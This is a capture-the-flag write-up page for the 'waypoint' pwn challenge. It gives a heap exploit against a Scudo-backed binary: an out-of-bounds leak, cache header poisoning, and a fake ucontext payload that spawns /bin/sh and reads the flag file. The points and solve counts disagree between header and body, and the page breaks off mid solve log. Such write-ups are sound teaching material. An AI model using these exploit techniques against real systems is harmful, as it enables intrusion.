@@ -1,0 +1,339 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>waypoint · BackdoorCTF 2026 write-up · zham</title>
+<meta name="description" content="A LINK leaked before a NODE, a poisoned Scudo header, then setcontext(packet). Pwn, 445 pts, 169 solves at BackdoorCTF 2026.">
+<link rel="canonical" href="https://backdoorctf-2026-writeups.pages.dev/writeups/waypoint/">
+<meta name="theme-color" content="#0f0f11">
+<meta name="color-scheme" content="dark">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="BackdoorCTF 2026 write-ups">
+<meta property="og:title" content="waypoint · BackdoorCTF 2026 write-up · zham">
+<meta property="og:description" content="A LINK leaked before a NODE, a poisoned Scudo header, then setcontext(packet). Pwn, 445 pts, 169 solves at BackdoorCTF 2026.">
+<meta property="og:url" content="https://backdoorctf-2026-writeups.pages.dev/writeups/waypoint/">
+<meta property="og:image" content="https://backdoorctf-2026-writeups.pages.dev/assets/og/waypoint.jpg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="waypoint · BackdoorCTF 2026 write-up · zham">
+<meta name="twitter:description" content="A LINK leaked before a NODE, a poisoned Scudo header, then setcontext(packet). Pwn, 445 pts, 169 solves at BackdoorCTF 2026.">
+<meta name="twitter:image" content="https://backdoorctf-2026-writeups.pages.dev/assets/og/waypoint.jpg">
+<link rel="icon" href="/assets/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/assets/site.css">
+<link rel="stylesheet" href="/assets/code.css">
+<script src="/assets/site.js" defer></script>
+</head>
+<body class="page-writeup c-pwn">
+<a class="skip" href="#main">Skip to content</a>
+<header class="topbar">
+  <div class="wrap">
+    <div class="topbar-inner">
+      <a class="brand" href="/" aria-label="BackdoorCTF 2026 write-ups, home">
+        <svg viewBox="0 0 32 32" aria-hidden="true"><rect x="1" y="1" width="30" height="30" rx="9" fill="#1a191e" stroke="rgba(255,255,255,.16)"/><path d="M10 24V13.5a6 6 0 0 1 12 0V24" fill="none" stroke="#ff8577" stroke-width="2.6" stroke-linecap="round"/><circle cx="16" cy="17" r="2.1" fill="#f5f1e8"/><rect x="15" y="18.2" width="2" height="4" rx="1" fill="#f5f1e8"/></svg>
+        <span class="brand-text"><b>BackdoorCTF 2026</b><small>write-ups by zham</small></span>
+      </a>
+      <nav class="pillnav" id="pillnav" aria-label="Main"><a href="/#board">Board</a><a href="/#receipt">Receipt</a><a href="/#about">About</a></nav>
+      <div class="topbar-actions">
+        <a class="ghost-btn" href="https://github.com/zhameersheraz/BackdoorCTF-2026-Writeups" target="_blank" rel="noopener"><svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M12 .5C5.65.5.5 5.65.5 12a11.5 11.5 0 0 0 7.86 10.92c.58.1.79-.25.79-.56v-2c-3.2.7-3.88-1.37-3.88-1.37-.53-1.34-1.29-1.7-1.29-1.7-1.05-.72.08-.7.08-.7 1.16.08 1.77 1.2 1.77 1.2 1.03 1.77 2.7 1.26 3.36.96.1-.75.4-1.26.73-1.55-2.55-.29-5.24-1.28-5.24-5.7 0-1.26.45-2.29 1.19-3.1-.12-.29-.52-1.46.11-3.05 0 0 .97-.31 3.18 1.18a11 11 0 0 1 5.79 0c2.2-1.49 3.17-1.18 3.17-1.18.63 1.59.23 2.76.12 3.05.74.81 1.18 1.84 1.18 3.1 0 4.43-2.69 5.4-5.25 5.69.41.36.78 1.06.78 2.14v3.17c0 .31.2.67.8.56A11.5 11.5 0 0 0 23.5 12C23.5 5.65 18.35.5 12 .5Z"/></svg><span>GitHub</span></a>
+        <button class="menu-btn" type="button" aria-label="Open menu" aria-expanded="false" aria-controls="pillnav"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg></button>
+      </div>
+    </div>
+  </div>
+</header>
+<main id="main">
+<div class="wu-top">
+  <div class="wrap">
+    <header class="wu-hero c-pwn">
+      <a class="crumb" href="/#board"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M19 12H5M11 18l-6-6 6-6"/></svg> All write-ups</a>
+      <div class="wu-tags">
+        <span class="tag tag-pwn">Pwn</span>
+        <span class="wu-pts">445 pts</span>
+        <span class="wu-solves">169 solves</span>
+        <span class="wu-date">Dec 20, 2026 · 4:26 PM</span>
+      </div>
+      <h1>waypoint</h1>
+      <p class="wu-hook">A LINK leaked before a NODE, a poisoned Scudo header, then setcontext(packet).</p>
+      <details class="flag-spoiler">
+  <summary>
+    <span class="fs-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="8" cy="15" r="4"/><path d="m11 12 8-8M15 8l3 3M18 5l2 2"/></svg></span>
+    <span class="fs-text"><span class="fs-closed">Reveal flag</span><span class="fs-open">Flag revealed</span></span>
+    <span class="fs-hint">spoiler</span>
+  </summary>
+  <div class="flag-body">
+    <code>flag{just_when_i_thought_i_was_out,_they_pull_me_back_in!}</code>
+    <button class="copy-btn" type="button" data-copy="flag{just_when_i_thought_i_was_out,_they_pull_me_back_in!}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg><span class="copy-label">Copy</span></button>
+  </div>
+</details>
+    </header>
+  </div>
+</div>
+
+<div class="wrap">
+  <div class="wu-layout">
+    <aside class="toc" aria-label="On this page"><p class="toc-title">On this page</p><ol><li class="toc-h2"><a href="#1-what-we-got">1. What we got</a></li><li class="toc-h2"><a href="#2-recon">2. Recon</a></li><li class="toc-h2"><a href="#3-the-leak-a-link-in-the-0x200-bytes-before-a-node">3. The leak: a LINK in the 0x200 bytes before a NODE</a></li><li class="toc-h2"><a href="#4-the-write-calibrate-edits-a-scudo-largeblock-header">4. The write: calibrate edits a Scudo LargeBlock header</a></li><li class="toc-h2"><a href="#5-wake-from-mark-to-setcontextpacket">5. wake: from mark to setcontext(packet)</a></li><li class="toc-h2"><a href="#6-solve-run">6. Solve run</a></li><li class="toc-h2"><a href="#7-flag">7. Flag</a></li><li class="toc-h2"><a href="#8-notes-what-i-learned">8. Notes / what I learned</a></li></ol></aside>
+    <div>
+      <details class="toc-mobile"><summary>On this page<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 9 6 6 6-6"/></svg></summary><ol><li class="toc-h2"><a href="#1-what-we-got">1. What we got</a></li><li class="toc-h2"><a href="#2-recon">2. Recon</a></li><li class="toc-h2"><a href="#3-the-leak-a-link-in-the-0x200-bytes-before-a-node">3. The leak: a LINK in the 0x200 bytes before a NODE</a></li><li class="toc-h2"><a href="#4-the-write-calibrate-edits-a-scudo-largeblock-header">4. The write: calibrate edits a Scudo LargeBlock header</a></li><li class="toc-h2"><a href="#5-wake-from-mark-to-setcontextpacket">5. wake: from mark to setcontext(packet)</a></li><li class="toc-h2"><a href="#6-solve-run">6. Solve run</a></li><li class="toc-h2"><a href="#7-flag">7. Flag</a></li><li class="toc-h2"><a href="#8-notes-what-i-learned">8. Notes / what I learned</a></li></ol></details>
+      <article class="prose">
+<h2 id="1-what-we-got">1. What we got</h2>
+<blockquote>
+<p>The relay never loses a route. It would love to tell you the same about your shell.</p>
+</blockquote>
+<p>Pwn, 469 points, 128 solves, author <code>d3let3</code>. Target: <code>nc 136.71.32.116 6026</code>.</p>
+<p><code>public (2).zip</code> contains <code>challenge</code> (26,624 bytes), <code>run.sh</code>, and <code>lib/</code> with <code>libscudo.so</code>, <code>libc.so.6</code>, <code>libm.so.6</code> and <code>ld-linux-x86-64.so.2</code>. <code>run.sh</code> preloads Scudo and runs the binary through the bundled loader:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">shell</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-sh"><span class="nb">export</span><span class="w"> </span><span class="nv">SCUDO_OPTIONS</span><span class="o">=</span><span class="s1">'release_to_os_interval_ms=-1:allocation_ring_buffer_size=0'</span>
+<span class="nv">LD_PRELOAD</span><span class="o">=</span><span class="s2">"</span><span class="nv">$BASE</span><span class="s2">/lib/libscudo.so"</span><span class="w"> </span><span class="se">\</span>
+<span class="nb">exec</span><span class="w"> </span><span class="s2">"</span><span class="nv">$BASE</span><span class="s2">/lib/ld-linux-x86-64.so.2"</span><span class="w"> </span>--library-path<span class="w"> </span><span class="s2">"</span><span class="nv">$BASE</span><span class="s2">/lib"</span><span class="w"> </span><span class="s2">"</span><span class="nv">$BASE</span><span class="s2">/challenge"</span>
+</code></pre></div>
+<p>So every malloc and free goes through Scudo, not glibc. The libc is Ubuntu GLIBC 2.39-0ubuntu8.12.</p>
+<p>The service is a "relay" console with regions, relay objects, storage and a save/restore pair:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">text</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-text">map                          show the region table
+move &lt;sector&gt;                change the active region
+info                         show relay state
+register &lt;size&gt;              create a relay object
+audit &lt;id&gt; &lt;off&gt; &lt;len&gt;       inspect a stored range
+assign &lt;name&gt;                attach a label
+reserve &lt;size&gt;               reserve relay storage
+calibrate &lt;id&gt; &lt;off&gt; &lt;len&gt;   update relay fields
+release &lt;id&gt;                 release relay storage
+upload &lt;len&gt;                 load a relay packet
+align &lt;size&gt;                 prepare relay storage
+bookmark                     mark current position
+wake                         return to mark
+manual                       show this list
+exit                         leave the relay
+</code></pre></div>
+<figure class="shot"><img alt="live session" decoding="async" height="800" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/waypoint/02-session.webp" srcset="/assets/waypoint/02-session-720.webp 720w, /assets/waypoint/02-session.webp 1220w" width="1220"/></figure>
+
+<h2 id="2-recon">2. Recon</h2>
+<p><code>analyze.py</code> dumps the ELF header, hardening, globals, handler addresses, and the Scudo and libc offsets from DWARF:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">text</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-text">== challenge ==
+size        : 26624 bytes
+class       : ELF64 little-endian x86-64, ET_DYN (PIE), entry 0x1170
+== hardening ==
+PIE         : yes (ET_DYN, DF_1_PIE)
+NX          : yes (PT_GNU_STACK RW)
+Canary      : yes (__stack_chk_fail)
+RELRO       : full (DT_FLAGS=0x8 DF_BIND_NOW, GNU_RELRO 0x5d08..0x6000)
+stripped    : no (.symtab present, 98 symbols)
+== globals ==
+  manifest_count     0x08000  size 0x4
+  manifest           0x08010  size 0x1800
+  packet             0x09810  size 0x800
+  packet_len         0x0a010  size 0x8
+  relay_workspace    0x0b000  size 0x2000
+  workspace_view()   = relay_workspace + 0x1000 = 0xc000
+</code></pre></div>
+<figure class="shot"><img alt="recon" decoding="async" height="1522" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/waypoint/01-recon.webp" srcset="/assets/waypoint/01-recon-720.webp 720w, /assets/waypoint/01-recon.webp 1220w" width="1220"/></figure>
+<p>The manifest is 0x100 entries of 0x18 bytes: <code>{ void *ptr; size_t size; int active; int kind; }</code>. <code>kind</code> is 0 for a NODE (<code>register</code>), 1 for a STORE (<code>reserve</code>) and 2 for a LINK (<code>assign</code>). <code>find_entry(id)</code> only returns an entry when <code>active != 0</code> and <code>ptr != 0</code>.</p>
+<p>The three object types:</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Command</th>
+<th>Allocation</th>
+<th>Contents</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>register &lt;size&gt;</code> (1..0x100)</td>
+<td><code>malloc(size)</code></td>
+<td>zeroed, <code>"NODE!!!"</code> at +0</td>
+</tr>
+<tr>
+<td><code>assign &lt;name&gt;</code></td>
+<td><code>malloc(0x80)</code></td>
+<td>zeroed, <code>"LINK!!"</code> at +0x20, self at +0x28, <code>entry_callback</code> (PIE+0x28e0) at +0x30, <code>write@GOT</code> at +0x38, name at +0x40, <code>0x51</code> at +0x60, <code>"active channel"</code> at +0x68</td>
+</tr>
+<tr>
+<td><code>reserve &lt;size&gt;</code> (0x20000..0x100000)</td>
+<td><code>malloc(size)</code></td>
+<td>zeroed 0x10 bytes, <code>"STORE"</code> at +0</td>
+</tr>
+</tbody>
+</table></div>
+<p>The two interesting commands are the ones with an offset:</p>
+<p><code>audit &lt;id&gt; &lt;off&gt; &lt;len&gt;</code> only accepts a NODE. <code>sample_span</code> allows <code>off &gt;= -0x200</code> and <code>len &lt;= 0x400</code>, and when <code>off &lt; 0</code> it requires <code>len &lt;= -off</code>. The read is then <code>process_vm_readv(getpid(), local, [ptr + off, len], 1, 0)</code> and the bytes are printed raw. With <code>off = -512, len = 512</code> that is exactly the 0x200 bytes <em>before</em> the NODE. That is an out-of-bounds read that stops just short of the object itself.</p>
+<p><code>calibrate &lt;id&gt; &lt;off&gt; &lt;len&gt;</code> only accepts a STORE. <code>field_span</code> accepts exactly two spans: <code>off = -0x30, len = 0x10</code> or <code>off = -0x28, len = 8</code>. The handler then calls <code>read_block(ptr + off, len)</code>, so it writes at most 16 bytes 0x30 bytes before a STORE. Everything else is rejected with <code>request rejected</code>.</p>
+<p><code>upload &lt;len&gt;</code> reads up to 0x800 bytes into the global <code>packet</code> at PIE+0x9810 and stores the length in <code>packet_len</code>. <code>bookmark</code> calls <code>getcontext(workspace_view() + 0x10)</code> and sets <code>workspace_view()-&gt;mark = workspace_view() + 0x10</code>; <code>wake</code> checks <code>mark</code> and calls <code>setcontext(mark)</code>. <code>info</code> prints <code>mark set</code> when <code>[0xc000] != 0</code>.</p>
+<p>So the program hands us an OOB read before a NODE and an OOB write before a STORE, and a <code>setcontext</code> on a pointer stored in the workspace. The rest is figuring out what sits before those objects in Scudo.</p>
+
+<h2 id="3-the-leak-a-link-in-the-0x200-bytes-before-a-node">3. The leak: a LINK in the 0x200 bytes before a NODE</h2>
+<p><code>register 128</code> is <code>malloc(0x80)</code> and <code>assign</code> is also <code>malloc(0x80)</code>. Scudo adds a 0x10-byte Chunk header, so the request is 0x90 and the default size class is 0xa0 (<code>MinSizeLog=5, MidSizeLog=8</code>: class = (0x90 + 0x1f) &gt;&gt; 5 = 5, size = 5 &lt;&lt; 5 = 0xa0). Both objects live in the same primary size class.</p>
+<p>Allocate 14 LINKs and 14 NODEs (14 is <code>MaxNumCachedHint</code> for the class) and scan every NODE with <code>audit &lt;id&gt; -512 512</code>. Scudo's primary allocator hands out 14-block batches in a shuffled order, so a LINK ends up inside the 0x200-byte window before some NODE. In the probe run the magic <code>LINK!!</code> showed up at window+0x20; in the solve run at window+0xc0.</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">text</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-text">$ python3 probe_leak.py
+[*] 14 LINK + 14 NODE allocated (malloc 0x80 + 0x10 header -&gt; class 0xa0)
+[*] audit 15 -512 512 -&gt; LINK!! at window+0x20
+    LINK struct (the 0x80 bytes found before the NODE):
+    +0x00  00 00 00 00 00 00 00 00  00 00 00 00 00 00 00 00  ................
+    +0x10  00 00 00 00 00 00 00 00  00 00 00 00 00 00 00 00  ................
+    +0x20  4c 49 4e 4b 21 21 00 00  50 a6 e0 29 3c 7c 00 00  LINK!!..P..)&lt;|..
+    +0x30  e0 88 2f 2a 47 7c 00 00  f0 d7 1d 2a 47 7c 00 00  ../*G|.....*G|..
+    +0x40  4c 45 41 4b 31 31 00 00  00 00 00 00 00 00 00 00  LEAK11..........
+    +0x60  51 00 00 00 00 00 00 00  61 63 74 69 76 65 20 63  Q.......active c
+    +0x70  68 61 6e 6e 65 6c 00 00  00 00 00 00 00 00 00 00  hannel..........
+    +0x28 self           = 0x7c3c29e0a650
+    +0x30 entry_callback = 0x7c472a2f88e0  -&gt; PIE  = 0x7c472a2f6000
+    +0x38 write          = 0x7c472a1dd7f0  -&gt; libc = 0x7c472a0c1000
+</code></pre></div>
+<figure class="shot"><img alt="leak" decoding="async" height="382" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/waypoint/03-leak.webp" srcset="/assets/waypoint/03-leak-720.webp 720w, /assets/waypoint/03-leak.webp 1220w" width="1220"/></figure>
+<p><code>entry_callback</code> is the code pointer the program stored in every LINK (PIE+0x28e0) and <code>write</code> is the value of the full-RELRO GOT slot at +0x38, which points into libc. The solver checks the low 12 bits (<code>0x8e0</code> and <code>0x7f0</code>) before trusting the bases, and scans all 14 nodes in case the first windows are empty.</p>
+<figure class="shot"><img alt="leak window" decoding="async" height="855" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/waypoint/06-leak-window.webp" srcset="/assets/waypoint/06-leak-window-720.webp 720w, /assets/waypoint/06-leak-window.webp 1600w" width="1600"/></figure>
+<p>That gives <code>PIE = entry_callback - 0x28e0</code> and <code>libc = write - 0x11c7f0</code>. From the bundled libc we also take <code>system = libc + 0x58750</code> (and <code>setcontext = libc + 0x4a960</code>, not needed directly).</p>
+
+<h2 id="4-the-write-calibrate-edits-a-scudo-largeblock-header">4. The write: calibrate edits a Scudo LargeBlock header</h2>
+<p><code>reserve 131072</code> is <code>malloc(0x20000)</code>. With the 0x10-byte Chunk header the request is 0x20010, larger than the biggest primary class (0x20000), so Scudo sends it to the secondary allocator (MapAllocator). A secondary block is laid out as:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">text</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-text">H+0x00  LargeBlock::Header.Prev
+H+0x08  LargeBlock::Header.Next
+H+0x10  LargeBlock::Header.CommitBase
+H+0x18  LargeBlock::Header.CommitSize
+H+0x20  LargeBlock::Header.MemMap
+H+0x30  Chunk header (0x10)
+H+0x40  user pointer returned by malloc
+</code></pre></div>
+<p>The returned pointer is <code>H + 0x40</code>, so <code>calibrate &lt;id&gt; -0x30 0x10</code> writes exactly <code>CommitBase</code> (H+0x10) and <code>CommitSize</code> (H+0x18). The alternative allowed span <code>-0x28 8</code> writes <code>CommitBase</code> only.</p>
+<p><code>release &lt;id&gt;</code> frees the block. Its <code>CommitSize</code> is 0x20000, which is below the secondary cache limit (<code>MaxEntrySize = 0x80000</code>, <code>MaxEntriesCount = 32</code>, <code>QuarantineSize = 0</code>), so Scudo caches it in <code>MapAllocatorCache</code> together with our <code>CommitBase</code> and <code>CommitSize</code>.</p>
+<p>The next <code>reserve 0x20000</code> retrieves that cache entry. <code>MapAllocatorCache::retrieve</code> computes:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">text</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-text">AllocPos  = roundDown(CommitBase + CommitSize - Size, 16)
+HeaderPos = AllocPos - 0x40
+</code></pre></div>
+<p>and checks that <code>HeaderPos &gt;= CommitBase</code>, that <code>AllocPos &lt;= CommitBase + 0x8000</code> (8 fragmented pages) and that <code>Diff = roundDown(HeaderPos, 0x1000) - CommitBase</code> is within 10% of the remaining block. If it accepts, <code>tryAllocateFromCache</code> builds a new header at <code>HeaderPos</code> with <code>H-&gt;CommitBase = Entry.CommitBase</code>, <code>H-&gt;CommitSize = Entry.CommitSize</code>, <code>H-&gt;MemMap = Entry.MemMap</code>, and returns <code>HeaderPos + 0x30</code>.</p>
+<p>We pick <code>CommitBase = PIE + 0x9810</code> (the <code>packet</code> buffer) and <code>CommitSize = 0x22820</code>:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">text</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-text">AllocPos  = roundDown(0x9810 + 0x22820 - 0x20000, 16) = 0xc030  (PIE-relative)
+HeaderPos = 0xc030 - 0x40 = 0xbff0
+H-&gt;CommitBase is written at HeaderPos + 0x10 = 0xc000 = workspace_view()
+</code></pre></div>
+<p><code>0xc000</code> is <code>workspace_view()</code>, so <code>workspace_view()-&gt;mark</code> becomes <code>packet = PIE + 0x9810</code>. The other header fields land on 0xc010 and 0xc020, inside <code>relay_workspace</code>, and the malloc return value is 0xc020, which is stored in the manifest as the new STORE and never used again.</p>
+<p>The probe shows the whole thing with the live values:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">text</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-text">$ python3 probe_poison.py
+[*] PIE  = 0x714500e30000
+[*] libc = 0x714500bfb000
+
+$ reserve 131072
+reserved 0x000000000000001c
+$ calibrate 0x1c -0x30 0x10   (CommitBase=0x714500e39810, CommitSize=0x22820)
+updated
+$ release 0x1c
+released
+$ reserve 131072
+reserved 0x000000000000001d
+$ info
+  │ objects  30
+  │ mark     set
+  │ packet   empty
+
+[*] AllocPos = roundDown(0x714500e39810 + 0x22820 - 0x20000, 16) = 0x714500e3c030
+[*] HeaderPos = AllocPos - 0x40 = 0x714500e3bff0
+[*] header CommitBase field at 0x714500e3c000 = workspace_view() -&gt; mark = packet
+[*] trigger reserve id = 0x1d, mark set = True
+</code></pre></div>
+<figure class="shot"><img alt="poison" decoding="async" height="496" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/waypoint/04-poison.webp" srcset="/assets/waypoint/04-poison-720.webp 720w, /assets/waypoint/04-poison.webp 1220w" width="1220"/></figure>
+<figure class="shot"><img alt="scudo cache" decoding="async" height="986" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/waypoint/07-scudo-cache.webp" srcset="/assets/waypoint/07-scudo-cache-720.webp 720w, /assets/waypoint/07-scudo-cache.webp 1600w" width="1600"/></figure>
+<p><code>info</code> reporting <code>mark set</code> is the proof that the header landed on 0xc000: the mark field is non-zero because the poisoned <code>CommitBase</code> is <code>packet</code>. The <code>objects 30</code> count is the 28 groom objects plus the two reserves.</p>
+
+<h2 id="5-wake-from-mark-to-setcontextpacket">5. wake: from mark to setcontext(packet)</h2>
+<p><code>wake</code> does <code>if (workspace_view()-&gt;mark != 0) setcontext(workspace_view()-&gt;mark)</code>. Since <code>mark</code> is now <code>packet</code> and <code>upload</code> lets us fill <code>packet</code> with up to 0x800 bytes, we upload a fake <code>ucontext_t</code> before poisoning the cache:</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">python</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-python"><span class="n">ctx</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">(</span><span class="mh">0x800</span><span class="p">)</span>
+<span class="n">ctx</span><span class="p">[</span><span class="mh">0x68</span><span class="p">]</span> <span class="o">=</span> <span class="n">packet</span> <span class="o">+</span> <span class="mh">0x300</span>        <span class="c1"># rdi -&gt; "/bin/sh"</span>
+<span class="n">ctx</span><span class="p">[</span><span class="mh">0xa0</span><span class="p">]</span> <span class="o">=</span> <span class="n">PIE</span> <span class="o">+</span> <span class="mh">0xc808</span>          <span class="c1"># rsp, inside relay_workspace</span>
+<span class="n">ctx</span><span class="p">[</span><span class="mh">0xa8</span><span class="p">]</span> <span class="o">=</span> <span class="n">libc</span> <span class="o">+</span> <span class="mh">0x58750</span>        <span class="c1"># rip = system</span>
+<span class="n">ctx</span><span class="p">[</span><span class="mh">0xe0</span><span class="p">]</span> <span class="o">=</span> <span class="n">packet</span> <span class="o">+</span> <span class="mh">0x1a8</span>        <span class="c1"># fpregs</span>
+<span class="n">ctx</span><span class="p">[</span><span class="mh">0x1a8</span><span class="p">]</span> <span class="o">=</span> <span class="mh">0x037f</span>               <span class="c1"># x87 control word</span>
+<span class="n">ctx</span><span class="p">[</span><span class="mh">0x1c0</span><span class="p">]</span> <span class="o">=</span> <span class="mh">0x1f80</span>               <span class="c1"># mxcsr</span>
+<span class="n">ctx</span><span class="p">[</span><span class="mh">0x300</span><span class="p">:</span><span class="mh">0x308</span><span class="p">]</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">"/bin/sh</span><span class="se">\x00</span><span class="s2">"</span>
+</code></pre></div>
+<p>Those are the glibc 2.39 offsets: <code>RDI</code> is at <code>ucontext+0x68</code>, <code>RSP</code> at +0xa0, <code>RIP</code> at +0xa8, the <code>fpregs</code> pointer at +0xe0, the x87 control word at <code>fpregs+0x00</code> and <code>mxcsr</code> at <code>fpregs+0x18</code>. <code>setcontext</code> loads the general registers, does <code>fldenv</code> on <code>fpregs</code> and <code>ldmxcsr</code>, then jumps to <code>rip</code> with <code>rsp</code> and <code>rdi</code> as set.</p>
+<p>So <code>wake</code> calls <code>system("/bin/sh")</code>. The solver then sends <code>echo SHELL_OK; id; cat /app/flag.txt ...; echo __END__</code> and reads the output.</p>
+<figure class="shot"><img alt="ucontext and timeline" decoding="async" height="942" loading="lazy" sizes="(max-width: 860px) calc(100vw - 40px), 760px" src="/assets/waypoint/08-ucontext-timeline.webp" srcset="/assets/waypoint/08-ucontext-timeline-720.webp 720w, /assets/waypoint/08-ucontext-timeline.webp 1600w" width="1600"/></figure>
+
+<h2 id="6-solve-run">6. Solve run</h2>
+<p>One connection, first attempt, 57.1 seconds total (about 1.4 s RTT to the remote; the 28 groom commands and the audit scans dominate the time):</p>
+<div class="code-block"><div class="code-head"><span class="code-lang">terminal</span><button aria-label="Copy code" class="code-copy" data-copy-code="" type="button"><svg aria-hidden="true" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round" stroke-width="2" viewbox="0 0 24 24"><rect height="11" rx="2" width="11" x="9" y="9"></rect><path d="M5 15V5a2 2 0 0 1 2-2h10"></path></svg><span class="copy-label">Copy</span></button></div><pre><code class="language-console"><span class="go">┌──(zham㉿kali)-[~/BackdoorCTF-2026/waypoint]</span>
+<span class="go">└─$ python3 solve.py</span>
+<span class="go">[   5.24s] connected to 136.71.32.116:6026</span>
+<span class="go">[  45.45s] groom: 14 LINK (malloc 0x80) + 14 NODE (malloc 0x80) in size class 0xa0</span>
+<span class="go">[  51.69s] audit node 0x12 -512 512 -&gt; LINK!! at +0xc0 (link_ptr=0x7b8320e05a50, name=LEAK03)</span>
+<span class="go">[  51.69s]   entry_callback = 0x7b91211b98e0  -&gt; PIE  = 0x7b91211b7000</span>
+<span class="go">[  51.69s]   write          = 0x7b912109e7f0  -&gt; libc = 0x7b9120f82000</span>
+<span class="go">[  51.69s]   system         = 0x7b9120fda750</span>
+<span class="go">[  52.69s] upload 2048 -&gt; fake ucontext at 0x7b91211c0810 (rdi=0x7b91211c0b10, rsp=0x7b91211c3808, rip=0x7b9120fda750)</span>
+<span class="go">[  54.31s] reserve 0x20000 -&gt; id 0x1c; calibrate -0x30 0x10: CommitBase=0x7b91211c0810 CommitSize=0x22820</span>
+<span class="go">[  54.79s] release 0x1c -&gt; cached with our CommitBase/CommitSize</span>
